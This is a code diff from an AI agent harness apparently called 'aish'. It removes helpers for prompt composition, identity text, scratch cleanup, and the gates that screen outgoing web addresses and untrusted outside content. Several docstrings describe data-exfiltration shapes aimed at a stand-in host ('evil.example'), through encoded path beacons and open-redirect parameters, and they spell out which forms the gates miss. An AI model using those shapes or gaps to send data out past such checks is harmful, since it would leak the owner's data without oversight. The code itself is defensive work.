-        return PLAN_UNCHANGED, "unchanged"
-    return plan_segment(current, replan_pending), "full"
-
-
-# JIT (H3, #444): the terminal's old usage note on `@<path>` rides the task
-# that uses one, in that task's reminder. Only a FILE that exists inside the
-# project directory is named — an `@handle` or the domain half of an address
-# never resolves to one — and only on the terminal, which is where the note
-# lived (the draft's disposition; the web composer's @ was never described).
-_AT_MENTION_RE = re.compile(r"(?<![\w@])@([^\s@]+)")
-_AT_MENTION_TRAILING = ".,;:!?)]}'\""
-AT_MENTION_NOTE = (
-    "THE USER'S MESSAGE MENTIONS FILES WITH @ (paths relative to the project "
-    "directory): {items}. When a file's contents matter to the task, read it with "
-    "read_file before answering."
-)
-
-
-def mentioned_files(task: str, cwd: str) -> list[tuple[str, str]]:
-    """(as written, absolute path) for each `@<path>` in the task naming a file
-    inside `cwd`, in order, each once."""
-    root = Path(cwd).resolve()
-    found: dict[str, str] = {}
-    for raw in _AT_MENTION_RE.findall(task or ""):
-        for written in dict.fromkeys((raw, raw.rstrip(_AT_MENTION_TRAILING))):
-            try:
-                path = (root / written).resolve()
-                if path.is_file() and files.contains(root, path):
-                    found.setdefault(written, str(path))
-                    break
-            except (OSError, ValueError):
-                continue
-    return list(found.items())
-
-
-def at_mention_note(task: str, cwd: str) -> str:
-    items = mentioned_files(task, cwd)
-    if not items:
-        return ""
-    return AT_MENTION_NOTE.format(items=provenance.disarm_markers(
-        "; ".join(f"@{written} = {path}" for written, path in items)
-    ))
-
-
-def task_reminder(
-    index: str,
-    preload_text: str = "",
-    rules_text: str = "",
-    scratch_dir: os.PathLike | str | None = None,
-    supersedes: bool = False,
-    objective_text: str = "",
-    plan_text: str = "",
-    trigger_text: str = "",
-    mention_text: str = "",
-    partial_menu: bool = False,
-    closest_tools: Iterable[str] = (),
-) -> str:
-    """The per-task system reminder: always the current local time (issue #36
-    — it lives here, not in the system prompt, so messages[0] stays
-    byte-stable for prompt caching and the time is fresh every task), plus
-    the preloaded knowledge when pre-flight retrieval found any (issue #40),
-    else the skills nudge whenever any skills/memory are advertised — and the
-    rules in force for this turn (#191), which are not knowledge to consult but
-    constraints the harness will enforce whatever the model concludes. The
-    chat's scratch path rides here too, for the reason at SCRATCH_IN_PLACE.
-    `supersedes` opens it with the notice that earlier reminders are history."""
-    now = datetime.datetime.now().astimezone().isoformat(timespec="seconds")
-    scratch = SCRATCH_REMINDER_LINE.format(scratch_dir=scratch_dir) + "\n" if scratch_dir else ""
-    time_note = f"{TASK_REMINDER_MARK}{scratch}Current local time: {now}</system-reminder>"
-    if supersedes:
-        time_note = f"{SUPERSEDES_EARLIER}\n{time_note}"
-    if rules_text:
-        time_note += "\n" + RULES_REMINDER.format(rules=rules_text)
-    if objective_text:
-        time_note += "\n" + OBJECTIVE_REMINDER.format(objective=objective_text)
-    if plan_text:
-        time_note += "\n" + OBJECTIVE_REMINDER.format(objective=plan_text)
-    if trigger_text:
-        time_note += "\n" + OBJECTIVE_REMINDER.format(objective=trigger_text)
-    if mention_text:
-        time_note += "\n" + OBJECTIVE_REMINDER.format(objective=mention_text)
-    if partial_menu:
-        time_note += "\n" + PARTIAL_MENU_REMINDER
-    if closest_tools:
-        time_note += "\n" + CLOSEST_TOOLS_REMINDER.format(names=", ".join(closest_tools))
-    if preload_text:
-        return f"{time_note}\n{PRELOAD_REMINDER.format(knowledge=preload_text)}"
-    return f"{time_note}\n{TASK_REMINDER}" if index else time_note
+_AT_MENTION_RE = agent_workspace._AT_MENTION_RE
+_AT_MENTION_TRAILING = agent_workspace._AT_MENTION_TRAILING
 
 
 # /learn — the user-triggered distillation pass. Runs as a normal task, so
@@ -2157,13 +1650,6 @@ LEARN_LESSONS_PROMPT = (
     "the user to confirm; once they confirm coverage, rename the file to "
     "lessons.md.bak with a shell command so it stops being loaded."
 )
-
-
-def learn_prompt(hint: str, lessons_path=None) -> str:
-    if hint.strip().casefold() == "lessons" and lessons_path:
-        return LEARN_LESSONS_PROMPT.format(path=lessons_path)
-    clause = f", with attention to: {hint.strip()}" if hint.strip() else ""
-    return LEARN_PROMPT.format(hint=clause)
 
 
 # /feedback (CLI and web) expands to one of these so both entry points share
@@ -2265,25 +1751,6 @@ FEEDBACK_SWITCH_NOTE = (
 )
 
 
-def feedback_prompt(hint: str = "", block_flow: bool = False, attachments: bool = False) -> str:
-    """The /feedback expansion. block_flow=True selects the web text-only path
-    (emit an `aish-issue` block, backend files it); the default classic path has
-    the model run `gh issue create` through the approval gate (CLI, or web
-    feedback with attachments that need the asset-upload workflow). attachments
-    appends the public-upload consent rules (#130): list the assets in the
-    draft with per-file exclude chips, upload only what survives review."""
-    hint = hint.strip()
-    clause = f" (their words: {hint})" if hint else ""
-    template = FEEDBACK_BLOCK_PROMPT if block_flow else FEEDBACK_CLASSIC_PROMPT
-    prompt = template.format(clause=clause)
-    if attachments and not block_flow:
-        prompt += (
-            "\nThe user attached logs, screenshots, or files — incorporate "
-            "them into the issue.\n" + FEEDBACK_ASSETS_RULES
-        )
-    return prompt
-
-
 # No side effects and no approval prompt — safe to run concurrently.
 # show_image belongs here despite writing a file: the only thing it can write is
 # an image into aish's OWN media store, never user state — the same reason
@@ -2360,31 +1827,6 @@ FRAGMENT_FREE_FETCHES = {
     "read_pdf": "source",
     "read_media": "source",
 }
-
-
-def _without_fragment(url: str) -> str:
-    """An http(s) address with its `#fragment` dropped; anything else as given.
-
-    A local path may legitimately contain `#`, and an address that does not parse
-    is left for the gate to refuse on its own terms."""
-    try:
-        parts = urllib.parse.urlsplit(url)
-    except ValueError:
-        return url
-    if parts.scheme.lower() not in ("http", "https") or "#" not in url:
-        return url
-    return urllib.parse.urlunsplit(parts._replace(fragment=""))
-
-
-def _fetched_args(name: str, args: dict) -> dict:
-    """The arguments the call is GATED and RUN with: the model's own, minus a
-    fragment it could not have needed (see FRAGMENT_FREE_FETCHES). A copy, so
-    the `call` record keeps the call as the model emitted it."""
-    key = FRAGMENT_FREE_FETCHES.get(name)
-    if key is None or not isinstance(args.get(key), str):
-        return args
-    stripped = _without_fragment(args[key])
-    return args if stripped == args[key] else {**args, key: stripped}
 
 # A tainted ATTENDED turn gates only an egress that CARRIES something. A plain
 # address is how reading the web works, and gating it would put a card in front
@@ -3113,22 +2555,6 @@ NEVER_TYPED = {
 #: describe the same value differently.
 _personal_words = secrets.personal_words
 
-
-def _ledger_host(host: str) -> str:
-    """The key `_personal_granted` is stored and read under.
-
-    **`www.` is stripped, and that is a deliberate difference from the egress
-    vouch.** The two press gates speak `_browse_host`'s vocabulary (www-less)
-    and the address arm speaks `urlsplit`'s (exact), so one value at one site
-    drew TWO cards — type it, then compose it, in either order. The vouch is
-    exact-matched because it is permanent, machine-wide and about a
-    DESTINATION; this ledger is per task and about a CONSEQUENCE — his address
-    reaching that shop — and `www.lot.com` and `lot.com` are the same shop and
-    the same consequence. So the exact-match rule that binds the vouch does not
-    bind this."""
-    said = (host or "").lower()
-    return said[4:] if said.startswith("www.") else said
-
 # Origin-gated knowledge writes (#196). remember/forget_memory auto-approve, and
 # that is deliberate: capturing a fact must stay frictionless. The reasoning is
 # attended-only, though — unattended, the text proposing the write can be an
@@ -3239,44 +2665,13 @@ REMEMBER_DENIED = (
 # harness speaking rather than as a blue bubble the owner never typed.
 AISH_NOTE = "[aish: "
 
-
-def outside_note(heading: str, text: str) -> str:
-    """Outside content as aish delivers it (`Agent.add_outside_note`): aish's
-    heading, the untrusted banner, then the content with its markers disarmed
-    so it can neither speak in aish's voice nor close the frame early."""
-    return f"{AISH_NOTE}{heading}]\n{web.UNTRUSTED_NOTE}{provenance.disarm_markers(text)}"
-
-
-# The heading prefix of an outside note that keeps EVERY later task in its
-# chat tainted, not only the next one (`add_outside_note(kept=True)`): the
-# daily inbox report (#142 W5), which the owner is meant to act on in that
-# chat afterwards. Content-borne, so a chat reopened cold from its log is
-# tainted by the same note — no flag has to survive a restart.
 KEPT_OUTSIDE = "outside content kept in this chat — "
-# The model's copy of a code-composed answer (`Agent.present`): the owner saw
-# the report itself; the model already holds it as the kept note.
 PRESENTED_POINTER = (
     "(aish's code showed the owner the report in the note above — the note itself, or a "
     "shorter brief composed by code from the same build, without its refs and settlement "
     "detail — exactly as code wrote it; no model composed it.)"
 )
 
-
-def holds_kept_outside(messages: list[dict]) -> bool:
-    """Does this conversation carry a kept outside note? Matched on the note's
-    opening, bare or inside the `NOTE_REMINDER` wrapper `_append` applies.
-    `disarm_markers` breaks `[aish:` inside outside content, so only aish's
-    own heading can open with it; the owner typing it only taints his chat."""
-    bare = AISH_NOTE + KEPT_OUTSIDE
-    wrapped = NOTE_REMINDER.split("{note}", 1)[0] + bare
-    return any(
-        m.get("role") == "user" and str(m.get("content") or "").startswith((bare, wrapped))
-        for m in messages
-    )
-
-# How every `[aish: …]` note reaches the model (§3.17): inside the tag the
-# system prompt already names as aish's voice (rule 2e). `_append` applies it,
-# so no call site can forget it; the measure script's arm D is this string.
 NOTE_REMINDER = "<system-reminder>\n{note}\n</system-reminder>"
 
 NOT_FOLLOWED_NOTE = (
@@ -3288,186 +2683,6 @@ REMEMBER_NO_APPROVER = (
     "write needs the owner's review and no approver is available. State the "
     "fact in your report instead; the owner can save it."
 )
-
-
-def _could_carry_a_value(parts: urllib.parse.SplitResult) -> bool:
-    """Is there anywhere in this address a declared value could be hiding?
-
-    Structural and deliberately crude: userinfo, a path past `/`, a query or a
-    fragment. A bare host carries nothing by construction, so the fault-state
-    clause has nothing to be uncertain about there (#353). Read only by the
-    unreadable arm — the arms that MATCH a value do not need it, because a match
-    is its own evidence."""
-    return bool(
-        parts.username
-        or parts.password
-        or parts.query
-        or parts.fragment
-        or parts.path.strip("/")
-    )
-
-
-def _exact_host(url: str) -> str:
-    """The host of an address in `_approved_hosts`' vocabulary, or "".
-
-    ONE reader for every path that decides a send vouch — the composed address,
-    the page a value was typed at, and the form's own destination (#346) — so
-    the three cannot spell one site three ways. Lowercase, no port, no
-    www-stripping: the vouch is EXACT-matched, and `_browse_host` speaks the
-    other, suffix-matched vocabulary.
-
-    "" for anything with no host in it, which every caller reads as *nothing was
-    established here* rather than as an answer."""
-    try:
-        return (urllib.parse.urlsplit(url).hostname or "").lower()
-    except ValueError:
-        return ""
-
-
-def _hosts_in_text(text: str) -> set[str]:
-    """Lowercased hostnames mentioned in owner-authored text (full URLs or
-    bare domain-looking tokens)."""
-    hosts: set[str] = set()
-    for url_host, bare in _HOST_TOKEN_RE.findall(text or ""):
-        token = (url_host or bare).lower()
-        # A URL netloc may carry userinfo/port — keep only the host part.
-        token = token.rsplit("@", 1)[-1].split(":", 1)[0].strip(".")
-        if token:
-            hosts.add(token)
-    return hosts
-
-
-def _addresses_in_text(text: str) -> list[str]:
-    """URL-shaped tokens in text: a host with a path, query or fragment
-    attached, or anything with an http(s) scheme.
-
-    Narrower than `_HOST_TOKEN_RE` on purpose. That one answers "which hosts
-    were named", which is what provenance is about; this one answers "is there
-    an ADDRESS here" — a place plus the thing stapled to it — which is the only
-    part of a search query that could be smuggling anything."""
-    return _ADDRESS_TOKEN_RE.findall(text or "")
-
-
-def _opaque_run(parts: urllib.parse.SplitResult) -> int:
-    """The length of the longest DATA-SHAPED token in this address, or 0.
-
-    Arm 4 of #341's attended predicate. Percent-decode the query, the fragment
-    and the path, cut them into runs of letters and digits, and ask each run
-    whether an ENCODER produced it rather than a person: twenty characters
-    mixing three character classes, or thirty-two of pure hex.
-
-    Measured against the owner's own week rather than chosen. Reddit ids are 7
-    characters, Amazon ASINs 10, YouTube ids 11 — all of them clear the bound
-    by a wide margin — while a `CAESaQ…` redirect blob and an AWS-style
-    signature are exactly what it is looking at. Two of the bound's details
-    came from the corpus disagreeing with the first version of it:
-    hyphens/underscores had to become separators (the corpus' own Amazon page
-    read as a 27-character three-class run), and the class count had to be
-    three rather than two (a two-class rule catches every `bosch-…-2024`
-    product slug on the Polish web).
-
-    **The cost, stated rather than left to be found.** A run of one or two
-    classes is missed: base32 (upper + digits), a plain lowercase word, an IBAN
-    (upper + digits). At a host with no provenance those are caught by arm 5 in
-    a query and by arm 7 in a PATH; at a host the owner DID vouch for they are
-    residual (a), unchanged by this issue.
-
-    This paragraph used to say a query was "the only place it can be read
-    back", and that was simply false: `evil.example/<encoded>` is the classic
-    beacon shape and its author reads it out of his own access logs. Arm 7
-    exists because of that sentence being wrong, and the sentence is corrected
-    here rather than deleted, because it is the reason the arm is there."""
-    for chunk in (parts.query, parts.fragment, parts.path):
-        if not chunk:
-            continue
-        for token in _OPAQUE_TOKEN_RE.findall(urllib.parse.unquote(chunk)):
-            if len(token) >= HEX_TOKEN_MIN and _HEX_TOKEN_RE.match(token):
-                return len(token)
-            if len(token) < OPAQUE_TOKEN_MIN:
-                continue
-            classes = sum(
-                any(test(c) for c in token)
-                for test in (str.islower, str.isupper, str.isdigit)
-            )
-            if classes >= OPAQUE_TOKEN_CLASSES:
-                return len(token)
-    return 0
-
-
-def _longest_path_run(parts: urllib.parse.SplitResult) -> int:
-    """The longest single run of letters and digits in this address's PATH.
-
-    Arm 7's measurement. Deliberately blind to character classes, unlike
-    `_opaque_run`: at a host with no provenance the question is not whether an
-    encoder made this string, it is whether the path has room to hide something
-    — and base32, lowercase and IBAN runs all hide things while carrying only
-    one or two classes. Chunking is what this cannot see; that residual is
-    named in `_value_finding` and pinned by a test."""
-    runs = _OPAQUE_TOKEN_RE.findall(urllib.parse.unquote(parts.path))
-    return max((len(run) for run in runs), default=0)
-
-
-def _address_carries_payload(url: str) -> bool:
-    """Does this address carry DATA, beyond the bare place it points at?
-
-    A query, a fragment, userinfo, a path past `PLAIN_PATH_MAX` or a host label
-    past `HOST_LABEL_MAX` are the five places data can be stapled to a URL.
-
-    **This is the UNATTENDED rule, and since #341 only that.** Nobody sees the
-    answer in a triggered session, so its bounds stay where they are. An
-    attended turn is asked `Agent._value_finding` instead, which reads the VALUE
-    about to be sent rather than the shape of the address carrying it — the
-    any-query and path-length triggers here matched every one of the five
-    distinct real URLs the owner was carded on in a week."""
-    try:
-        # A scheme-less token is still an address; without the `//` urlsplit
-        # would read the host as the start of the path.
-        parts = urllib.parse.urlsplit(url if "//" in url else f"//{url}", scheme="https")
-    except ValueError:
-        return True  # unparseable → fail closed, as the host branch does
-    if parts.query or parts.fragment or parts.username or parts.password:
-        return True
-    if len(parts.path.strip("/")) > PLAIN_PATH_MAX:
-        return True
-    host = (parts.hostname or "").lower()
-    return any(len(label) > HOST_LABEL_MAX for label in host.split("."))
-
-
-def _forwards_elsewhere(url: str) -> bool:
-    """Does this address aim at a SECOND destination from inside itself?
-
-    The one thing a grant on a site cannot cover. An open redirect
-    (`?next=https://evil.example/?d=…`), an SSRF forward, or credentials in
-    userinfo all send the request, or the reader, somewhere the owner was never
-    shown — so a yes given for `allegro.pl` says nothing about them. Asked of
-    the query and the fragment only: a nested address in the PATH is what
-    `PLAIN_PATH_MAX` already bounds.
-
-    **What this does NOT catch, stated rather than papered over:** a redirect
-    parameter naming a BARE host — `?to=evil.example`, no scheme and no path —
-    reads as an ordinary query value, because `_ADDRESS_TOKEN_RE` wants a
-    scheme or a domain with something hanging off it. Widening it here would
-    mean gating any search whose terms merely look like a domain, which is the
-    nagging this change exists to stop. The residual is narrow, and it is worth
-    being precise about why: a bare host is a HOP, not a payload — to smuggle
-    anything the value has to carry it, and a value carrying a secret is
-    address-shaped or long enough to trip the tests above. So this closes
-    scheme-bearing and pathed forwards out of a vouched site; it does not close
-    open-redirect exfiltration in general and must not be described as if it
-    did."""
-    try:
-        parts = urllib.parse.urlsplit(url if "//" in url else f"//{url}", scheme="https")
-    except ValueError:
-        return True  # unparseable → fail closed, as every other reader here does
-    if parts.username or parts.password:
-        return True
-    composed = urllib.parse.unquote(f"{parts.query} {parts.fragment}")
-    # The PRESENCE of a nested address, not whether that address itself carries
-    # anything: in a redirect parameter a bare `https://evil.example/x` IS the
-    # forward, and asking it the payload question — the rule that is right for
-    # a SEARCH query, where a domain is a search term — would wave it through.
-    return bool(_addresses_in_text(composed))
-
 
 def format_secs(seconds: float) -> str:
     if seconds < 60:
@@ -3738,58 +2953,9 @@ OPENED_LINKS_MAX = 20000
 TRIM_STUBBED_MAX = 40
 
 
-def owner_name() -> str:
-    """Who aish works for, as §1 of the core names him: the account's full
-    name, else its login. A property of the machine, so the render is
-    byte-stable across calls, chats and restarts."""
-    try:
-        full = pwd.getpwuid(os.getuid()).pw_gecos.split(",")[0].strip()
-    except (KeyError, OSError):
-        full = ""
-    return full or getpass.getuser()
-
-
-def system_prompt(
-    scratch_dir: os.PathLike | str | None = None,
-    *,
-    scratch_in_reminder: bool = False,
-    surface: str = DEFAULT_SURFACE,
-    identity: str = "",
-) -> str:
-    """The core prompt rendered for one surface. Deterministic: the same
-    surface, identity and platform yield the same bytes every call."""
-    if surface not in SURFACES:
-        raise ValueError(f"unknown surface {surface!r}; expected one of {SURFACES}")
-    side = 1 if surface == "web" else 2
-    text = _VARIANT_RE.sub(lambda m: m.group(side), SYSTEM_PROMPT_TEMPLATE)
-    note = _PLATFORM_NOTES.get(
-        sys.platform,
-        f"This machine runs {sys.platform}: when unsure of a flag, read_docs(<command>) first.",
-    )
-    text = text.format(owner=owner_name(), platform_note=note)
-    text = text.replace(IDENTITY_SLOT + "\n", identity + "\n" if identity else "")
-    if scratch_dir and not scratch_in_reminder:
-        text += "\n\n" + SCRATCH_IN_PLACE.format(scratch_dir=scratch_dir)
-    return text
-
-
-def take_surface(context: str) -> tuple[str, str]:
-    """(surface, context without its declaration). A context that declares
-    none renders the default surface."""
-    match = _SURFACE_SLOT_RE.search(context)
-    if match is None:
-        return DEFAULT_SURFACE, context
-    return match.group(1), (context[: match.start()] + context[match.end():]).strip("\n")
-
-
-# Where the core wants the identity section (§1 of SYSTEM_PROMPT_TEMPLATE,
-# which writes this token literally). It used to sit in the per-surface usage
-# notes; H3 (#444) folded those into the core and the slot came with it. Every
-# compose fills it from the agent's LIVE (model, provider) — so a
-# /model switch, a resume onto the recorded model, or a per-session override
-# corrects the identity on the next rebuild instead of describing the backend
-# the server happened to start with (the bug: a local mlx chat told it was
-# gemini on Google's cloud, privacy warning included).
+# Prompt-composition & workspace helpers live in `context_assembler.py` and
+# `agent_workspace.py` (imported above and re-exported here). Keep the slot and
+# provider table here for `test_vocab.py` and direct test imports.
 IDENTITY_SLOT = "<aish:identity>"
 
 PROVIDER_LABELS = {
@@ -3799,233 +2965,6 @@ PROVIDER_LABELS = {
     "claude-max": "Anthropic Claude (subscription)",
     "local": "OpenAI-compatible server",
 }
-
-
-def identity_context(model: str, provider: str) -> str:
-    """The one system-prompt section that depends on where the model runs."""
-    if provider == "ollama":
-        return (
-            f"- YOUR IDENTITY: you are the local model '{model}' running through Ollama "
-            "ON THIS MACHINE — you are NOT a cloud service and NOT accessed over any API. "
-            "The Ollama process (ollama / llama-server, often ~20+ GB RAM) that the user "
-            "sees in `top`/`ps` IS you: it is the server executing your weights right now. "
-            "If the user stops Ollama, quits the Ollama app, or runs `killall llama-server` "
-            "/ `ollama stop`, YOU STOP MID-ANSWER — you would be killing "
-            "yourself. So when the user is hunting memory hogs or asks about that process, "
-            "say plainly that it is you; never recommend or run a command that kills it "
-            "without first warning that it cuts this chat off until Ollama is back, "
-            "and let them decide."
-        )
-    if provider == "local":
-        try:
-            where = backends.local_url()
-        except backends.BackendError:
-            where = ""  # the identity is no place to report a broken config
-        where = where or f"the address in {backends.LOCAL_URL_WHERE}"
-        return (
-            f"- YOUR IDENTITY: you are the model '{model}' served by the user's own "
-            f"OpenAI-compatible server at {where} — not a cloud service, and not Ollama. "
-            "aish executes approved commands on this machine and sends this conversation "
-            "to that server over the network. Stopping Ollama does not affect this chat; "
-            "stopping that server stops you mid-answer."
-        )
-    label = PROVIDER_LABELS.get(provider, provider)
-    model_desc = f"the model '{model}'" if model else "a Claude model"
-    return (
-        f"- YOUR IDENTITY: you are {model_desc}, reached over the {label} "
-        "cloud API — you do NOT run on this machine. aish executes approved commands "
-        f"locally and sends only this conversation to {label}. PRIVACY: everything "
-        "in the conversation — the user's messages, files you read, command output — "
-        f"leaves this machine for {label}'s servers, so be conservative about "
-        "pulling sensitive local data (keys, credentials, personal files) into "
-        "context, and warn the user before reading such files. Local Ollama models "
-        "are unrelated to you; stopping Ollama does not affect this chat."
-    )
-
-
-def compose_system_content(
-    base_context: str,
-    cwd: str,
-    lessons_path=None,
-    index: str | None = None,
-    scratch_dir: os.PathLike | str | None = None,
-    scratch_in_reminder: bool = False,
-    identity: str = "",
-    tool_index: str = "",
-) -> str:
-    """The full system message: the core rendered for the surface the
-    caller's context declares (`surface_slot`) + that context + the live
-    skills/memory index. Rebuilt at every run_task so entries created
-    mid-session (or after /cd) are advertised without a restart.
-    Deterministic: unchanged inputs yield a byte-identical string, keeping
-    prompt caches valid. With `scratch_in_reminder` it is also identical
-    across CHATS, which is what lets a new chat reuse a cache at all.
-    `identity` fills the core's IDENTITY_SLOT from the agent's live model,
-    so it says what is actually serving this chat — same model, same bytes,
-    so caches stay valid until the model really changes."""
-    if index is None:
-        index = skills.knowledge_index(cwd, lessons_path)
-    surface, base_context = take_surface(base_context)
-    content = system_prompt(
-        scratch_dir, scratch_in_reminder=scratch_in_reminder, surface=surface, identity=identity
-    )
-    content += f"\n\n{base_context}" if base_context else ""
-    # The tool index BEFORE the knowledge index: it changes only when a tool
-    # is installed or removed, the knowledge index whenever an entry is
-    # touched, and what is stable belongs earlier in a cached prefix.
-    content += f"\n\n{tool_index}" if tool_index else ""
-    return content + (f"\n\n{index}" if index else "")
-
-
-def environment_context(cwd: str) -> str:
-    if sys.platform == "darwin":
-        os_desc = f"macOS {platform.mac_ver()[0]}"
-    else:
-        os_desc = platform.platform(terse=True)
-    return (
-        "Environment:\n"
-        # No start time: it changed the system message on every restart (web)
-        # and every session (CLI), defeating the prompt cache, and the current
-        # time already arrives with each task.
-        f"- project directory (all commands run here): {cwd}\n"
-        f"- user: {getpass.getuser()}\n"
-        f"- OS: {os_desc} ({platform.machine()})"
-    )
-
-
-def _report_path(scratch_dir: Path, title: str, data: bytes) -> Path:
-    """Where `make_report` keeps these bytes: named after the title, since the
-    name travels with the file when the owner shares it, and never laid over a
-    different report of the same name — an earlier chip must keep opening the
-    document it was made with. Identical bytes reuse their file."""
-    stem = re.sub(r"[^\w]+", "-", unicodedata.normalize("NFC", title)).strip("-_")[:60]
-    stem = stem.strip("-_") or "report"
-    folder = scratch_dir / "reports"
-    for n in itertools.count(1):
-        path = folder / (f"{stem}.pdf" if n == 1 else f"{stem}-{n}.pdf")
-        try:
-            if not path.exists() or path.read_bytes() == data:
-                return path
-        except OSError:
-            continue
-    raise AssertionError("unreachable")
-
-
-def _remove_scratch(path: Path) -> None:
-    """Delete a scratch workspace, ignoring errors — cleanup is best-effort
-    and must never raise from a finalizer/close()."""
-    shutil.rmtree(path, ignore_errors=True)
-
-
-def chat_scratch_dir(state_dir: os.PathLike | str, session_path: os.PathLike | str) -> Path:
-    """Where one CHAT's scratch workspace lives — keyed on its session log.
-
-    ONE definition, shared by the Agent that opens it and the server that
-    collects it, so the two can never key it differently.
-    """
-    return Path(state_dir) / "scratch" / Path(session_path).stem
-
-
-def _open_scratch(
-    state_dir: os.PathLike | str | None, current_session: Callable[[], Path] | None
-) -> tuple[Path, bool]:
-    """(workspace, ephemeral) — the chat's own scratch dir when this agent is
-    backed by a session log, a throwaway temp dir when it is not.
-
-    Resolved so it matches operand realpaths on macOS (/var -> /private): the
-    approval gate compares this against resolved command operands.
-
-    An unwritable state dir falls back to the temp dir rather than raising: a
-    scratch workspace is never a reason for a session not to start.
-    """
-    if state_dir is not None and current_session is not None:
-        try:
-            target = chat_scratch_dir(state_dir, current_session())
-            target.mkdir(parents=True, exist_ok=True)
-            return target.resolve(), False
-        except OSError:
-            pass
-    return Path(tempfile.mkdtemp(prefix="aish-scratch-")).resolve(), True
-
-
-def remove_chat_scratch(
-    state_dir: os.PathLike | str, session_path: os.PathLike | str
-) -> None:
-    """Collect one chat's scratch workspace. The chat owns it, so deleting the
-    chat is what deletes it (#258)."""
-    _remove_scratch(chat_scratch_dir(state_dir, session_path))
-
-
-def prune_chat_scratch(state_dir: os.PathLike | str) -> list[Path]:
-    """Delete every chat scratch workspace whose session log is gone, and
-    return what went (#258).
-
-    The log IS the owner: a workspace with no log has nobody left to collect
-    it — a chat deleted before this existed, or a process killed between the
-    two. Call it while no session is open (server start), so a live chat that
-    has not yet written its first record cannot be mistaken for an orphan.
-    """
-    return _prune_orphans(state_dir, Path(state_dir) / "scratch")
-
-
-def chat_skill_runs_dir(state_dir: os.PathLike | str, session_path: os.PathLike | str) -> Path:
-    """Where one CHAT's third-party skill runs live (#467 slice 2c) — one
-    level under the skill-runs store, keyed on the session log exactly as
-    `chat_scratch_dir` is, and for the same reason: the agent that writes a
-    run and the server or terminal that deletes the chat must name it alike.
-
-    Deliberately NOT inside the chat's scratch: the store is outside content
-    and recordless, and the scratch is the acting model's own cardless pen."""
-    return Path(state_dir) / "skill-runs" / Path(session_path).stem
-
-
-def remove_chat_skill_runs(
-    state_dir: os.PathLike | str, session_path: os.PathLike | str
-) -> None:
-    """Destroy one chat's skill runs with the chat, as its scratch is — not
-    trashed: the trash holds the conversation, not its whole footprint."""
-    _remove_scratch(chat_skill_runs_dir(state_dir, session_path))
-
-
-def prune_chat_skill_runs(state_dir: os.PathLike | str) -> list[Path]:
-    """`prune_chat_scratch` for the skill-runs store: every chat folder whose
-    session log is gone. Chat lifecycle, not age — a live chat's runs stay
-    however old they are. Same calling rule: before any session is open."""
-    return _prune_orphans(state_dir, Path(state_dir) / "skill-runs")
-
-
-def chat_subagent_runs_dir(state_dir: os.PathLike | str, session_path: os.PathLike | str) -> Path:
-    """Where one CHAT's subagents' runs live (docs/subagents.md):
-    `chat_skill_runs_dir`'s shape and reason, in a store of its own."""
-    return Path(state_dir) / "subagent-runs" / Path(session_path).stem
-
-
-def remove_chat_subagent_runs(
-    state_dir: os.PathLike | str, session_path: os.PathLike | str
-) -> None:
-    """Destroy one chat's subagent runs with the chat, as its scratch is."""
-    _remove_scratch(chat_subagent_runs_dir(state_dir, session_path))
-
-
-def prune_chat_subagent_runs(state_dir: os.PathLike | str) -> list[Path]:
-    """`prune_chat_skill_runs` for the subagent-runs store. Same calling rule:
-    before any session is open."""
-    return _prune_orphans(state_dir, Path(state_dir) / "subagent-runs")
-
-
-def _prune_orphans(state_dir: os.PathLike | str, root: Path) -> list[Path]:
-    """Delete each directory under `root` whose `<state_dir>/<name>.jsonl`
-    session log is gone, and return what went."""
-    removed: list[Path] = []
-    try:
-        entries = sorted(root.iterdir())
-    except OSError:
-        return removed
-    for entry in entries:
-        if entry.is_dir() and not (Path(state_dir) / f"{entry.name}.jsonl").exists():
-            _remove_scratch(entry)
-            removed.append(entry)
-    return removed
 
 
 def _stop_reason(message: Any, envelope: Any) -> str:
@@ -4216,155 +3155,6 @@ def _oldest_first(policy: str) -> bool:
     # oldest-first loops. (`mid_task_budget` also walks oldest-first and
     # records false here — pre-existing, and its own loop.)
     return policy.endswith("oldest_first") or policy in ("mid_task_args", "mid_task_turns")
-
-
-@dataclasses.dataclass
-class _PlannedStub:
-    """One message a trim pass would rewrite, planned without touching the
-    message or the continuation store (#429). `fields` replace the message's
-    own and carry the planned key; `build` makes them for another key ("" =
-    the store could not take the text). The deltas are exact: characters of
-    message content, and characters of the request as JSON (`payload_chars`)."""
-
-    fields: dict
-    build: Callable[[str], dict]
-    key: str
-    cached: str
-    source: "tool_plugins.ContinuationSource | None"
-    content_delta: int
-    payload_delta: int
-
-    @property
-    def shrinks(self) -> bool:
-        if "content" in self.fields:
-            return self.content_delta < 0 and self.payload_delta < 0
-        return self.payload_delta < 0
-
-
-def _json_len(value: Any) -> int:
-    """A value's length inside the request as `backends.payload_chars`
-    measures it (ASCII-escaped JSON)."""
-    return len(json.dumps(value, default=str))
-
-
-def _arg_text_len(value: Any) -> int:
-    return len(value) if isinstance(value, str) else len(json.dumps(value, ensure_ascii=False))
-
-
-def _args_json_len(tool_calls: list[dict]) -> int:
-    """The calls' arguments as the OpenAI-shape converter carries them: each
-    one JSON text, itself a string inside the request's JSON."""
-    return sum(
-        _json_len(json.dumps((call.get("function") or {}).get("arguments") or {}))
-        for call in tool_calls
-    )
-
-
-def _stub_shrinks(message: dict, fields: dict) -> bool:
-    """Is the stub, as it will actually be written, shorter than what it
-    replaces — in characters and in the request? (#429)"""
-    if "content" in fields:
-        old, new = message.get("content") or "", fields["content"]
-        return len(new) < len(old) and _json_len(new) < _json_len(old)
-    return _args_json_len(fields["tool_calls"]) < _args_json_len(message.get("tool_calls") or [])
-
-
-def _note_spans(content: str, notes: list[tuple[str, str]] | None) -> list[dict]:
-    """Where each registered note sits in a result, as offsets — so the record
-    points into its own content and the words are never stored twice. A note
-    the final content no longer holds is dropped: a span must point at the
-    words, or it is a claim about text that is not there."""
-    spans = []
-    for source, text in notes or []:
-        at = content.rfind(text)
-        if at >= 0:
-            spans.append({"source": source, "at": at, "chars": len(text)})
-    return spans
-
-
-def _serialize(message: dict) -> dict:
-    keys = ("role", "content", "tool_name", "images", "documents", "interim")
-    record = {k: message[k] for k in keys if k in message}
-    if message.get("tool_calls"):
-        record["tool_calls"] = _logged_tool_calls(message["tool_calls"])
-    return record
-
-
-def _logged_tool_calls(tool_calls: list[dict]) -> list[dict]:
-    """The calls an assistant message made, as the log keeps them (#422).
-
-    Without them a reopened chat — every chat, after every restart of
-    aish-web — held each earlier result with no call before it, and the
-    converters relabel such a result as a `user` message: the model was shown
-    turn after turn of itself announcing work that then happened on its own,
-    and on the replayed turn that stalled it announced and stopped in 14 of 24
-    samples, against 0 of 10 with the calls put back.
-
